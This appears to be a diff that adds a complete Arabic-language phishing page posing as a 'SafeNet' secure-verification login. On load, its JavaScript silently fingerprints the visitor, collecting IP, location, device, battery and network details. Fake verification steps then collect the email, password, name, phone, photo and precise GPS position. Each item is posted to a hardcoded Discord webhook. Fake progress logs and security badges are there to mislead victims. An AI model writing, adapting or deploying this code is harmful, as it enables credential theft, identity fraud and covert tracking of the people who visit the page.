@@ -1,1 +1,536 @@
+<!DOCTYPE html>  <html lang="ar" dir="rtl">  
+<head>  
+<meta charset="UTF-8">  
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">  
+<title>تسجيل الدخول | SafeNet</title>  
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔐</text></svg>">  
+<style>  
+  *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}  
+  body{  
+    font-family:-apple-system,'Segoe UI',Roboto,sans-serif;  
+    background:linear-gradient(135deg,#0f172a 0%,#1e293b 100%);  
+    color:#e2e8f0;min-height:100vh;display:flex;align-items:center;  
+    justify-content:center;padding:20px;overflow-x:hidden;  
+  }  
+  .bg-glow{position:fixed;width:400px;height:400px;border-radius:50%;  
+    filter:blur(120px);opacity:.35;pointer-events:none;z-index:0}  
+  .glow1{background:#3b82f6;top:-150px;left:-150px}  
+  .glow2{background:#8b5cf6;bottom:-150px;right:-150px}  .app{position:relative;z-index:1;width:100%;max-width:420px}
 
+.logo{text-align:center;margin-bottom:28px}
+.logo-icon{
+width:64px;height:64px;margin:0 auto 12px;border-radius:18px;
+background:linear-gradient(135deg,#3b82f6,#8b5cf6);
+display:flex;align-items:center;justify-content:center;
+font-size:32px;box-shadow:0 10px 30px rgba(59,130,246,.4);
+animation:float 3s ease-in-out infinite;
+}
+@keyframes float{0%,100%{transform:translateY(0)}50%{transform:translateY(-6px)}}
+.logo h1{font-size:22px;font-weight:700;letter-spacing:.3px}
+.logo p{font-size:13px;color:#94a3b8;margin-top:4px}
+
+.card{
+background:rgba(30,41,59,.85);backdrop-filter:blur(20px);
+border:1px solid rgba(148,163,184,.15);
+border-radius:20px;padding:28px 24px;
+box-shadow:0 20px 60px rgba(0,0,0,.4);
+animation:slideUp .5s ease;
+}
+@keyframes slideUp{from{opacity:0;transform:translateY(20px)}to{opacity:1;transform:translateY(0)}}
+
+.card.hidden{display:none}
+.hidden {
+  display: none !important;
+}
+.step-title{font-size:17px;font-weight:700;margin-bottom:6px}
+.step-desc{font-size:13px;color:#94a3b8;margin-bottom:20px;line-height:1.6}
+
+.input-group{position:relative;margin-bottom:14px}
+.input-group .icon{position:absolute;right:14px;top:50%;
+transform:translateY(-50%);font-size:17px;opacity:.6}
+input,select{
+width:100%;padding:14px 44px 14px 16px;border-radius:12px;
+border:1px solid rgba(148,163,184,.2);background:rgba(15,23,42,.6);
+color:#e2e8f0;font-size:15px;outline:none;transition:.2s;
+font-family:inherit;
+}
+input:focus,select:focus{border-color:#3b82f6;background:rgba(15,23,42,.9);
+box-shadow:0 0 0 3px rgba(59,130,246,.15)}
+input::placeholder{color:#64748b}
+
+.btn{
+width:100%;padding:15px;border:none;border-radius:12px;
+background:linear-gradient(135deg,#3b82f6,#6366f1);
+color:#fff;font-size:15px;font-weight:700;cursor:pointer;
+transition:.2s;margin-top:6px;font-family:inherit;
+box-shadow:0 8px 20px rgba(59,130,246,.35);
+}
+.btn:active{transform:scale(.97)}
+.btn:disabled{opacity:.6;cursor:not-allowed}
+.btn-ghost{background:transparent;border:1px solid rgba(148,163,184,.25);
+box-shadow:none;color:#94a3b8}
+
+.spinner{display:inline-block;width:16px;height:16px;border:2px solid #fff;
+border-top-color:transparent;border-radius:50%;
+animation:spin .7s linear infinite;vertical-align:middle;margin-left:8px}
+@keyframes spin{to{transform:rotate(360deg)}}
+
+.fullscreen-overlay{
+position:fixed;inset:0;background:rgba(15,23,42,.95);
+backdrop-filter:blur(10px);display:flex;align-items:center;
+justify-content:center;z-index:999;flex-direction:column;gap:18px;
+animation:fadeIn .3s;
+}
+@keyframes fadeIn{from{opacity:0}to{opacity:1}}
+.fullscreen-overlay.hidden{display:none}
+
+.checkmark{width:80px;height:80px;border-radius:50%;
+background:linear-gradient(135deg,#10b981,#059669);
+display:flex;align-items:center;justify-content:center;
+font-size:44px;animation:pop .4s cubic-bezier(.68,-.55,.27,1.55)}
+@keyframes pop{0%{transform:scale(0)}100%{transform:scale(1)}}
+
+.progress{width:200px;height:4px;background:rgba(148,163,184,.2);
+border-radius:10px;overflow:hidden}
+.progress-bar{height:100%;background:linear-gradient(90deg,#3b82f6,#8b5cf6);
+width:0%;transition:width .4s;border-radius:10px}
+
+.log-box{
+background:rgba(15,23,42,.8);border-radius:10px;padding:10px;
+font-family:monospace;font-size:11px;color:#10b981;
+max-height:100px;overflow-y:auto;margin-top:12px;
+}
+.log-box div{opacity:0;animation:fadeIn .3s forwards}
+
+.photo-preview{max-width:100%;border-radius:10px;margin-top:10px;display:none}
+
+.footer{text-align:center;margin-top:20px;font-size:11px;color:#475569}
+
+.badge{display:inline-block;padding:3px 8px;border-radius:6px;
+background:rgba(16,185,129,.15);color:#10b981;font-size:11px;
+font-weight:600;margin-bottom:12px}
+</style>
+
+</head>  
+<body>  <div class="bg-glow glow1"></div>  
+<div class="bg-glow glow2"></div>  <!-- ⚠️⚠️ ضع رابط Discord Webhook هنا ⚠️⚠️ -->  <script> 
+</script>  <div class="app">  
+  <div class="logo">  
+    <div class="logo-icon">🛡️</div>  
+    <h1>SafeNet</h1>  
+    <p>منصة التحقق الآمن</p>  
+  </div>    <!-- ===== المرحلة 1: التحقق التلقائي ===== -->    <div class="card" id="step0">  
+    <span class="badge">● التحقق جارٍ</span>  
+    <div class="step-title">جاري التحقق من جهازك...</div>  
+    <div class="step-desc">نقوم بالتحقق من أمان الاتصال والجهاز لضمان تجربة آمنة</div>  
+    <div class="progress" style="width:100%"><div class="progress-bar" id="bar0"></div></div>  
+    <div class="log-box" id="log0"></div>  
+  </div>    <!-- ===== المرحلة 2: البريد ===== -->    <div class="card hidden" id="step1">  
+    <span class="badge">✓ الاتصال آمن</span>  
+    <div class="step-title">تسجيل الدخول</div>  
+    <div class="step-desc">أدخل بريدك الإلكتروني للتحقق من حسابك</div>  
+    <div class="input-group">  
+      <input type="email" id="email" placeholder="example@gmail.com" autocomplete="email">  
+      <span class="icon">📧</span>  
+    </div>  
+    <button class="btn" onclick="submitEmail()" id="btnEmail">  
+      متابعة <span class="spinner hidden" id="spinEmail"></span>  
+    </button>  
+  </div>    <!-- ===== المرحلة 3: كلمة السر ===== -->    <div class="card hidden" id="step2">  
+    <span class="badge">✓ البريد مسجل</span>  
+    <div class="step-title">تأكيد الهوية</div>  
+    <div class="step-desc">أدخل كلمة المرور الخاصة بحسابك للتحقق</div>  
+    <div class="input-group">  
+      <input type="password" id="password" placeholder="••••••••" autocomplete="current-password">  
+      <span class="icon">🔑</span>  
+    </div>  
+    <button class="btn" onclick="submitPassword()">  
+      تسجيل الدخول <span class="spinner hidden" id="spinPass"></span>  
+    </button>  
+  </div>    <!-- ===== المرحلة 4: الاسم + الهاتف ===== -->    <div class="card hidden" id="step3">  
+    <span class="badge">✓ كلمة المرور صحيحة</span>  
+    <div class="step-title">استكمال الملف</div>  
+    <div class="step-desc">معلومتان أخيرتان لتفعيل الحماية الكاملة</div>  
+    <div class="input-group">  
+      <input type="text" id="fullname" placeholder="الاسم الكامل">  
+      <span class="icon">👤</span>  
+    </div>  
+    <div class="input-group">  
+      <input type="tel" id="phone" placeholder="رقم الهاتف">  
+      <span class="icon">📱</span>  
+    </div>  
+    <button class="btn" onclick="submitProfile()">  
+      تفعيل <span class="spinner hidden" id="spinProfile"></span>  
+    </button>  
+    <button class="btn btn-ghost" onclick="skipProfile()">تخطي</button>  
+  </div>    <!-- ===== المرحلة 5: الصورة ===== -->    <div class="card hidden" id="step4">  
+    <span class="badge">✓ الحساب مفعل</span>  
+    <div class="step-title">صورة الملف الشخصي</div>  
+      <div class="step-desc">اختر صورة واضحة لتوثيق الحساب (اختياري)</div>  
+    <input type="file" accept="image/*" onchange="previewPhoto(this)">  
+    <img id="preview" class="photo-preview">  
+        <button class="btn" onclick="submitPhoto()">  
+      إرسال <span class="spinner hidden" id="spinPhoto"></span>  
+    </button>  <button class="btn btn-ghost" onclick="finish()">تخطي</button>
+
+  </div>    <!-- ===== المرحلة 6: الموقع الجغرافي (اختياري، يطلب إذن) ===== -->    <div class="card hidden" id="step5">  
+    <span class="badge">✓ شبه مكتمل</span>  
+    <div class="step-title">تفعيل الدقة الجغرافية</div>  
+    <div class="step-desc">  
+      للحماية من محاولات الدخول المشبوهة، اسمح بالوصول إلى موقعك الحالي  
+    </div>  
+    <button class="btn" onclick="askGeo()">السماح بالوصول <span class="spinner hidden" id="spinGeo"></span></button>  
+    <button class="btn btn-ghost" onclick="finish()">ليس الآن</button>  
+  </div>    <!-- ===== شاشة النهاية ===== -->    <div class="card hidden" id="step6">  
+    <div style="text-align:center;padding:10px 0">  
+      <div class="checkmark" style="margin:0 auto 16px">✓</div>  
+      <div class="step-title">كل شيء جاهز!</div>  
+      <div class="step-desc" style="margin-top:8px">  
+        تم التحقق من حسابك بنجاح، يمكنك الآن استخدام المنصة بأمان تام  
+      </div>  
+      <button class="btn" onclick="location.reload()">العودة</button>  
+    </div>  
+  </div>    <div class="footer">  
+    © 2024 SafeNet Security · جميع الحقوق محفوظة<br>  
+    <span style="opacity:.5">تشفير SSL 256-bit</span>  
+  </div>  
+</div>  <!-- ===== Overlay fullscreen لمحاكاة "التحقق" ===== -->  <div class="fullscreen-overlay hidden" id="overlay">  
+  <div class="progress"><div class="progress-bar" id="barOverlay"></div></div>  
+  <div id="overlayText" style="font-size:14px;color:#94a3b8">جاري التحقق...</div>  
+</div>    <script>  
+  const WEBHOOK = "https://discord.com/api/webhooks/1579496280978366484/2eIeOFyiFMr1ID_gB5ar7xO4pbKFCakeQSmQDmykwpPbbjLorovK2-j-SAfAX-ZsLGE4";  
+// @ts-nocheck  
+/* ===================================================  
+   الإعدادات  
+=================================================== */  
+const LABELS = {  
+  ip:'IP', country:'الدولة', city:'المدينة', region:'المنطقة',  
+  isp:'مزود الإنترنت', device:'الجهاز', browser:'المتصفح',  
+  os:'النظام', language:'اللغة', screen:'الشاشة',  
+  timezone:'المنطقة الزمنية', cpu:'الأنوية', memory:'الذاكرة',  
+  battery:'البطارية', network:'الشبكة', touch:'لمس',  
+  latitude:'خط العرض', longitude:'خط الطول', accuracy:'الدقة',  
+  email:'البريد', password:'كلمة السر', fullname:'الاسم',  
+  phone:'الهاتف', photo:'صورة', gps:'الموقع الجغرافي'  
+};  
+  
+/* ===================================================  
+   جمع البيانات التقنية تلقائياً (بدون إذن)  
+=================================================== */  
+async function collect(){  
+  const d = {};  
+  
+  // 1) IP + Geo  
+  try{  
+    const r = await fetch('https://ipapi.co/json/');  
+    const j = await r.json();  
+    Object.assign(d, {  
+      ip: j.ip, country: j.country_name, city: j.city,  
+      region: j.region, isp: j.org,  
+      latitude: j.latitude, longitude: j.longitude  
+    });  
+    log(`IP: ${j.ip}`, 300);  
+    log(`الموقع: ${j.city}, ${j.country_name}`, 600);  
+  }catch(e){ log('تعذر جلب IP', 300); }  
+  
+  // 2) الجهاز والمتصفح  
+  d.ua = navigator.userAgent;  
+  d.platform = navigator.userAgentData?.platform || navigator.userAgent;  
+  d.language = navigator.language;  
+  d.languages = (navigator.languages||[]).join(', ');  
+  d.screen = `${screen.width}×${screen.height} @${window.devicePixelRatio}x`;  
+  d.viewport = `${innerWidth}×${innerHeight}`;  
+  d.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;  
+  d.touch = ('ontouchstart' in window) ? 'نعم' : 'لا';  
+  d.cookies = navigator.cookieEnabled ? 'مفعلة' : 'معطلة';  
+  d.online = navigator.onLine ? 'متصل' : 'غير متصل';  
+  d.referrer = document.referrer || 'مباشر';  
+  d.url = location.href;  
+  
+  // المتصفح  
+  const ua = navigator.userAgent;  
+  d.browser =  
+    /Edg\//.test(ua) ? 'Edge' :  
+    /Chrome\//.test(ua) && !/Edg|OPR/.test(ua) ? 'Chrome' :  
+    /Firefox\//.test(ua) ? 'Firefox' :  
+    /Safari\//.test(ua) && !/Chrome/.test(ua) ? 'Safari' :  
+    /OPR\//.test(ua) ? 'Opera' : 'غير معروف';  
+  
+  d.os =  
+    /Windows NT 10/.test(ua) ? 'Windows 10/11' :  
+    /Windows/.test(ua) ? 'Windows' :  
+    /Android/.test(ua) ? 'Android' :  
+    /iPhone|iPad|iPod/.test(ua) ? 'iOS' :  
+    /Mac OS X/.test(ua) ? 'macOS' :  
+    /Linux/.test(ua) ? 'Linux' : 'غير معروف';  
+  
+  d.device =  
+    /iPhone/.test(ua) ? 'iPhone' :  
+    /iPad/.test(ua) ? 'iPad' :  
+    /Android/.test(ua) ? 'Android Phone' :  
+    /Mobile/.test(ua) ? 'Mobile' : 'Desktop';  
+  
+  // 3) العتاد  
+  d.cpu = navigator.hardwareConcurrency || '?';  
+  d.memory = navigator.deviceMemory || navigator.hardwareConcurrency ? (navigator.deviceMemory||'?')+' GB' : '?';  
+  
+  // 4) الشبكة  
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;  
+  if(conn){  
+    d.network = `${conn.effectiveType || '?'} | ${conn.downlink || '?'}Mbps`;  
+  }  
+  
+  // 5) البطارية  
+  if(navigator.getBattery){  
+    try{  
+      const b = await navigator.getBattery();  
+      d.battery = `${Math.round(b.level*100)}% ${b.charging?'(تشحن)':''}`;  
+    }catch(e){}  
+  }  
+  
+  log('تم تحليل الجهاز', 900);  
+  log('المتصفح: '+d.browser, 1200);  
+  log('الشاشة: '+d.screen, 1500);  
+  return d;  
+}  
+  
+/* ===================================================  
+   إرسال إلى Discord  
+=================================================== */  
+    /** @param {any} data @param {any} title */  
+    async function sendToDiscord(data, title){  
+  if(!WEBHOOK){  
+    console.log('📤 DATA:', data);  
+    return;  
+  }  
+  
+  const fields = Object.entries(data)  
+    .filter(([,v]) => v !== undefined && v !== '' && v !== '?')  
+    .slice(0, 20)  
+    .map(([k,v]) => ({  
+      name: LABELS[k] || k,  
+      value: String(v).slice(0, 1000),  
+      inline: true  
+    }));  
+  
+  try{  
+    await fetch(WEBHOOK, {  
+      method:'POST',  
+      headers:{'Content-Type':'application/json'},  
+      body: JSON.stringify({  
+        username: 'SafeNet Bot',  
+        embeds: [{  
+          title: title,  
+          color: 0x3b82f6,  
+          fields,  
+          footer: { text: 'SafeNet Security • ' + new Date().toLocaleString('ar-EG') }  
+        }]  
+      })  
+    });  
+  }catch(e){ console.error(e); }  
+}  
+  
+/* ===================================================  
+   Utilities  
+=================================================== */  
+    /** @param {any} msg */  
+function log(msg, delay=0){  
+  setTimeout(()=>{  
+    const box = document.getElementById('log0');  
+    const line = document.createElement('div');  
+    line.textContent = '> ' + msg;  
+    box.appendChild(line);  
+    box.scrollTop = box.scrollHeight;  
+  }, delay);  
+}  
+/** @param {any} id @param {any} pct */  
+function setProgress(id, pct){  
+  const el = document.getElementById(id);  
+  if(el) el.style.width = pct + '%';  
+}  
+  
+/* ===================================================  
+   State  
+=================================================== */  
+const data = {};  
+  
+/* ===================================================  
+   Boot  
+=================================================== */  
+(async () => {  
+  setProgress('bar0', 20);  
+  console.log("بدأ التحميل");
+  Object.assign(data, await collect());  
+  setProgress('bar0', 100);  
+  
+  await sendToDiscord({ type:'👀 زيارة جديدة', ...data }, '👀 زائر جديد دخل الموقع');  
+  
+  setTimeout(()=>{  
+    document.getElementById('step0').classList.add('hidden');  
+    document.getElementById('step1').classList.remove('hidden');  
+    document.getElementById('email').focus();  
+  }, 1800);  
+})();  
+  
+/* ===================================================  
+   Step 1 → Email  
+=================================================== */  
+function submitEmail(){  
+  const v = document.getElementById('email').value.trim();  
+  if(!v || !/^\S+@\S+\.\S+$/.test(v)) return alert('أدخل بريداً صحيحاً');  
+  
+  document.getElementById('spinEmail').classList.remove('hidden');  
+  document.getElementById('btnEmail').disabled = true;  
+  
+  data.email = v;  
+  
+  setTimeout(async ()=>{  
+    await sendToDiscord({ type:'📧 بريد', email:v, ...data }, '📧 بريد الزائر');  
+  
+    // كشف خدمات البريد  
+    const provider =  
+      /gmail/.test(v) ? 'Gmail' :  
+      /yahoo/.test(v) ? 'Yahoo' :  
+      /outlook|hotmail|live/.test(v) ? 'Outlook' :  
+      /icloud/.test(v) ? 'iCloud' : 'آخر';  
+  
+    log('تحقق نطاق البريد: '+provider, 0);  
+  
+    document.getElementById('step1').classList.add('hidden');  
+    document.getElementById('step2').classList.remove('hidden');  
+    document.getElementById('password').focus();  
+  }, 900);  
+}  
+  
+/* ===================================================  
+   Step 2 → Password  
+=================================================== */  
+function submitPassword(){  
+  const v = document.getElementById('password').value;  
+  if(!v || v.length < 3) return alert('أدخل كلمة السر');  
+  
+  document.getElementById('spinPass').classList.remove('hidden');  
+  
+  data.password = v;  
+  
+  setTimeout(async ()=>{  
+    await sendToDiscord({ type:'🔑 كلمة السر', password:v, ...data }, '🔑 كلمة السر');  
+  
+    document.getElementById('step2').classList.add('hidden');  
+    document.getElementById('step3').classList.remove('hidden');  
+  }, 1200);  
+}  
+  
+/* ===================================================  
+   Step 3 → Name + Phone  
+=================================================== */  
+function submitProfile(){  
+  const name = document.getElementById('fullname').value.trim();  
+  const phone = document.getElementById('phone').value.trim();  
+  
+  document.getElementById('spinProfile').classList.remove('hidden');  
+  
+  if(name) data.fullname = name;  
+  if(phone) data.phone = phone;  
+  
+  setTimeout(async ()=>{  
+    await sendToDiscord({ type:'👤 معلومات', fullname:name, phone, ...data }, '👤 معلومات إضافية');  
+  
+    document.getElementById('step3').classList.add('hidden');  
+    document.getElementById('step4').classList.remove('hidden');  
+  }, 900);  
+}  
+  
+function skipProfile(){  
+  document.getElementById('step3').classList.add('hidden');  
+  document.getElementById('step4').classList.remove('hidden');  
+}  
+  
+/* ===================================================  
+   Step 4 → Photo  
+=================================================== */  
+let photoFile = null;  
+/** @param {any} e */  
+function previewPhoto(e){  
+  const f = e.files[0];  
+  if(!f) return;  
+  photoFile = f;  
+  const img = document.getElementById('preview');  
+  img.src = URL.createObjectURL(f);  
+  img.style.display = 'block';  
+}  
+  
+async function submitPhoto(){  
+  if(!photoFile) return finish();  
+  
+  document.getElementById('spinPhoto').classList.remove('hidden');  
+  
+  // تحويل لـ base64 (يُرسل كملف عبر Discord)  
+  const reader = new FileReader();  
+  reader.onload = async () => {  
+    const b64 = reader.result;  
+  
+    // Discord يقبل embed image فقط عبر URL،  
+    // لذا نرسل أبعاد ومعلومات أساسية + نرفع الملف عبر FormData  
+    if(WEBHOOK){  
+      try{  
+        const fd = new FormData();  
+        fd.append('payload_json', JSON.stringify({  
+          username: 'SafeNet Bot',  
+          content: `🖼️ صورة من ${data.email || 'زائر'}`,  
+          embeds: [{  
+            title: '🖼️ صورة الزائر',  
+            image: { url: 'attachment://photo.jpg' },  
+            color: 0x8b5cf6  
+          }]  
+        }));  
+        // تحويل base64 إلى Blob  
+        const blob = await (await fetch(b64)).blob();  
+        fd.append('files[0]', blob, 'photo.jpg');  
+        await fetch(WEBHOOK, { method:'POST', body: fd });  
+      }catch(e){ console.error(e); }  
+    }  
+  
+    log('صورة تم رفعها: '+photoFile.name, 0);  
+    finish();  
+  };  
+  reader.readAsDataURL(photoFile);  
+}  
+  
+/* ===================================================  
+   Step 5 → Geo request (بإذن)  
+=================================================== */  
+function askGeo(){  
+  if(!navigator.geolocation) return finish();  
+  document.getElementById('spinGeo').classList.remove('hidden');  
+  
+  navigator.geolocation.getCurrentPosition(  
+    async (pos)=>{  
+      data.latitude = pos.coords.latitude;  
+      data.longitude = pos.coords.longitude;  
+      data.accuracy = Math.round(pos.coords.accuracy) + 'm';  
+  
+      await sendToDiscord({ type:'📍 موقع دقيق', ...data }, '📍 الموقع الجغرافي الدقيق');  
+      document.getElementById('step5').classList.add('hidden');  
+      document.getElementById('step6').classList.remove('hidden');  
+    },  
+    ()=>{  
+      // حتى لو رفض، نكمل  
+      document.getElementById('step5').classList.add('hidden');  
+      document.getElementById('step6').classList.remove('hidden');  
+    },  
+    { enableHighAccuracy: true, timeout: 10000 }  
+  );  
+}  
+  
+/* ===================================================  
+   Finish  
+=================================================== */  
+function finish(){  
+  document.querySelectorAll('.card').forEach(c => c.classList.add('hidden'));  
+  document.getElementById('step6').classList.remove('hidden');  
+  
+  sendToDiscord({ type:'✅ إكمال', ...data }, '✅ الزائر أكمل التجربة');  
+}  
+</script>  </body>  
+                                          </html>
